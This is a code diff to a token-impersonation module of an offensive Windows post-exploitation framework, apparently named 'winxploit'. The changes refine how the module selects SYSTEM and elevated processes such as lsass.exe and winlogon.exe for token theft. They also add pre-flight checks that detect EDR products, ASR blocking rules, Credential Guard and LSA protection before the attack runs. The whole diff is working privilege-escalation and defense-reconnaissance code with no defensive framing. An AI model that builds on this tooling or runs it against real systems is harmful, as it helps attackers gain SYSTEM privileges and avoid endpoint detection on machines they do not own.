@@ -32,6 +32,7 @@ MITRE ATT&CK: T1134.001 (Access Token Manipulation: Token
 
 from __future__ import annotations
 
+import logging
 import re
 from datetime import UTC, datetime
 from typing import Any
@@ -47,6 +48,14 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.defense_check import (
+    check_asr_rules,
+    check_credential_guard,
+    check_edr_presence,
+)
+from winxploit.utils.locale import parse_tasklist, parse_whoami_priv
+
+logger = logging.getLogger(__name__)
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -228,33 +237,30 @@ class TokenImpersonation(BaseModule):
                     details="Unable to enumerate token privileges",
                 )
 
-            # Check for impersonation-related privileges
-            has_impersonate = self._parse_privilege_state(
-                stdout, "SeImpersonatePrivilege"
-            )
-            has_debug = self._parse_privilege_state(
-                stdout, "SeDebugPrivilege"
-            )
-            has_assign = self._parse_privilege_state(
-                stdout, "SeAssignPrimaryTokenPrivilege"
-            )
+            # Parse privileges using locale-aware parser
+            privs = parse_whoami_priv(stdout)
+            priv_map = {p.name: p for p in privs}
+
+            imp_priv = priv_map.get("SeImpersonatePrivilege")
+            dbg_priv = priv_map.get("SeDebugPrivilege")
+            assign_priv = priv_map.get("SeAssignPrimaryTokenPrivilege")
 
             capabilities = []
-            if has_impersonate and has_impersonate.lower() == "enabled":
+            if imp_priv and imp_priv.enabled:
                 capabilities.append("SeImpersonatePrivilege")
-            if has_debug and has_debug.lower() == "enabled":
+            if dbg_priv and dbg_priv.enabled:
                 capabilities.append("SeDebugPrivilege")
-            if has_assign and has_assign.lower() == "enabled":
+            if assign_priv and assign_priv.enabled:
                 capabilities.append("SeAssignPrimaryTokenPrivilege")
 
             if not capabilities:
                 # Check if any are present but disabled
                 disabled = []
-                if has_impersonate:
+                if imp_priv:
                     disabled.append("SeImpersonatePrivilege")
-                if has_debug:
+                if dbg_priv:
                     disabled.append("SeDebugPrivilege")
-                if has_assign:
+                if assign_priv:
                     disabled.append("SeAssignPrimaryTokenPrivilege")
 
                 if disabled:
@@ -320,11 +326,8 @@ class TokenImpersonation(BaseModule):
                     output="\n".join(output_lines),
                 )
 
-            priv_list = self._parse_all_privileges(stdout)
-            enabled_privs = [
-                p["name"] for p in priv_list
-                if p["state"].lower() == "enabled"
-            ]
+            priv_list = parse_whoami_priv(stdout)
+            enabled_privs = [p.name for p in priv_list if p.enabled]
             output_lines.append(
                 f"[+] Enabled privileges: {', '.join(enabled_privs) or 'none'}"
             )
@@ -448,6 +451,55 @@ class TokenImpersonation(BaseModule):
     # Internal helpers
     # ======================================================================
 
+    async def pre_flight_checks(self, session: Any) -> list[str]:
+        """Check for EDR, ASR rules, and credential protections that may
+        interfere with token impersonation."""
+        warnings: list[str] = []
+
+        try:
+            edr_products = await check_edr_presence(session)
+            if edr_products:
+                warnings.append(
+                    f"EDR/AV detected: {', '.join(edr_products)} -- "
+                    "token impersonation and process token access are "
+                    "heavily monitored and may trigger alerts"
+                )
+        except Exception as exc:
+            logger.debug("EDR pre-flight check failed: %s", exc)
+
+        try:
+            enforcing, audit = await check_asr_rules(session)
+            injection_asr = "56a863a9-875e-4185-98a7-b882c64b5ce5"
+            if injection_asr in enforcing:
+                warnings.append(
+                    f"ASR rule BLOCKING: {enforcing[injection_asr]} -- "
+                    "this may prevent token operations on protected processes"
+                )
+            elif injection_asr in audit:
+                warnings.append(
+                    f"ASR rule in AUDIT mode: {audit[injection_asr]} -- "
+                    "operations may succeed but will generate alerts"
+                )
+        except Exception as exc:
+            logger.debug("ASR pre-flight check failed: %s", exc)
+
+        try:
+            cred_guard, lsa_ppl = await check_credential_guard(session)
+            if cred_guard:
+                warnings.append(
+                    "Credential Guard is ACTIVE -- impersonated tokens "
+                    "may have reduced credential access"
+                )
+            if lsa_ppl:
+                warnings.append(
+                    "LSA PPL (RunAsPPL) is ACTIVE -- token access to "
+                    "lsass.exe will be restricted"
+                )
+        except Exception as exc:
+            logger.debug("Credential Guard pre-flight check failed: %s", exc)
+
+        return warnings
+
     async def _exec(self, session: Any, command: str) -> tuple[str, str, int]:
         """Execute a command and return (stdout, stderr, return_code)."""
         result = await session.execute(command)
@@ -459,68 +511,67 @@ class TokenImpersonation(BaseModule):
             )
         return (str(result) if result else "", "", 0)
 
-    @staticmethod
-    def _parse_privilege_state(whoami_output: str, privilege: str) -> str | None:
-        """Return the state string for *privilege* or ``None`` if absent."""
-        for line in whoami_output.splitlines():
-            stripped = line.strip()
-            if stripped.startswith(privilege):
-                parts = stripped.split()
-                if len(parts) >= 2:
-                    return parts[-1]
-        return None
-
-    @staticmethod
-    def _parse_all_privileges(whoami_output: str) -> list[dict[str, str]]:
-        """Parse all privileges from ``whoami /priv`` output."""
-        privileges: list[dict[str, str]] = []
-        in_table = False
-
-        for line in whoami_output.splitlines():
-            stripped = line.strip()
-            if not stripped:
-                continue
-            if stripped.startswith("===") or stripped.startswith("---"):
-                in_table = True
-                continue
-            if not in_table or not stripped.startswith("Se"):
-                continue
-
-            parts = stripped.split()
-            if len(parts) >= 2:
-                privileges.append({
-                    "name": parts[0],
-                    "state": parts[-1],
-                    "description": " ".join(parts[1:-1]),
-                })
-
-        return privileges
-
     async def _enumerate_system_processes(
         self, session: Any
     ) -> list[dict[str, Any]]:
-        """Return a list of ``{name, pid}`` for SYSTEM processes."""
+        """Return a list of ``{name, pid}`` for SYSTEM processes.
+
+        Uses WMI to query well-known SYSTEM process names.  This is
+        locale-independent (unlike ``tasklist /fi "USERNAME eq ..."``
+        which only works on English Windows).
+        """
         stdout, _, rc = await self._exec(
             session,
-            'tasklist /fi "USERNAME eq NT AUTHORITY\\SYSTEM" /fo csv /nh',
+            'wmic process where "'
+            "Name='winlogon.exe' or Name='lsass.exe' or "
+            "Name='services.exe' or Name='csrss.exe' or "
+            "Name='smss.exe' or Name='svchost.exe'"
+            '" get Name,ProcessId /format:csv',
         )
         processes: list[dict[str, Any]] = []
         if rc != 0 or not stdout:
-            return processes
+            return await self._enumerate_system_processes_fallback(session)
 
         for line in stdout.splitlines():
-            line = line.strip().strip('"')
-            if not line or line.lower().startswith("info:"):
+            line = line.strip()
+            if not line or line.lower().startswith("node"):
                 continue
-            parts = [p.strip('"') for p in line.split('","')]
-            if len(parts) >= 2:
+            parts = line.split(",")
+            if len(parts) >= 3:
                 try:
-                    processes.append({
-                        "name": parts[0],
-                        "pid": int(parts[1]),
-                    })
+                    name = parts[1].strip()
+                    pid = int(parts[2].strip())
+                    if name and pid > 0:
+                        processes.append({"name": name, "pid": pid})
                 except (ValueError, IndexError):
                     continue
+
+        return processes or await self._enumerate_system_processes_fallback(session)
+
+    async def _enumerate_system_processes_fallback(
+        self, session: Any
+    ) -> list[dict[str, Any]]:
+        """Fallback SYSTEM process enumeration using tasklist + locale-aware
+        parsing.  Filters by well-known SYSTEM process names."""
+        stdout, _, rc = await self._exec(
+            session, "tasklist /fo csv /nh"
+        )
+        if rc != 0 or not stdout:
+            return []
+
+        system_names = {
+            "system", "smss.exe", "csrss.exe", "wininit.exe",
+            "services.exe", "lsass.exe", "winlogon.exe", "svchost.exe",
+            "lsm.exe", "spoolsv.exe",
+        }
+        processes: list[dict[str, Any]] = []
+        all_procs = parse_tasklist(stdout)
+        for proc in all_procs:
+            if proc["name"].lower() in system_names:
+                processes.append({
+                    "name": proc["name"],
+                    "pid": proc["pid"],
+                })
 
         return processes
 
@@ -531,25 +582,13 @@ class TokenImpersonation(BaseModule):
         stdout, _, rc = await self._exec(
             session, "tasklist /fo csv /nh"
         )
-        processes: list[dict[str, Any]] = []
         if rc != 0 or not stdout:
-            return processes
+            return []
 
-        for line in stdout.splitlines():
-            line = line.strip().strip('"')
-            if not line or line.lower().startswith("info:"):
-                continue
-            parts = [p.strip('"') for p in line.split('","')]
-            if len(parts) >= 2:
-                try:
-                    processes.append({
-                        "name": parts[0],
-                        "pid": int(parts[1]),
-                    })
-                except (ValueError, IndexError):
-                    continue
-
-        return processes
+        return [
+            {"name": proc["name"], "pid": proc["pid"]}
+            for proc in parse_tasklist(stdout)
+        ]
 
     @staticmethod
     def _select_target_pid(
@@ -570,14 +609,30 @@ class TokenImpersonation(BaseModule):
                 return system_procs[0]["pid"]
 
         elif target_token == "admin":
-            # Look for explorer.exe or other admin processes
-            # (Heuristic: prefer explorer.exe as it's the most common
-            # admin interactive process)
+            # Prefer processes that typically run elevated (admin context).
+            # explorer.exe is NOT necessarily elevated; prefer known
+            # elevated process names first.
+            elevated_names = [
+                "mmc.exe", "dllhost.exe", "taskmgr.exe",
+                "setup.exe", "msiexec.exe", "consent.exe",
+            ]
+            system_pids = {p["pid"] for p in system_procs}
+            for name in elevated_names:
+                for proc in all_procs:
+                    if (
+                        proc["name"].lower() == name
+                        and proc["pid"] not in system_pids
+                        and proc["pid"] > 4
+                    ):
+                        return proc["pid"]
+            # Fall back to explorer.exe (common interactive process)
             for proc in all_procs:
-                if proc["name"].lower() == "explorer.exe":
+                if (
+                    proc["name"].lower() == "explorer.exe"
+                    and proc["pid"] not in system_pids
+                ):
                     return proc["pid"]
             # Fall back to any non-system process
-            system_pids = {p["pid"] for p in system_procs}
             for proc in all_procs:
                 if proc["pid"] not in system_pids and proc["pid"] > 4:
                     return proc["pid"]
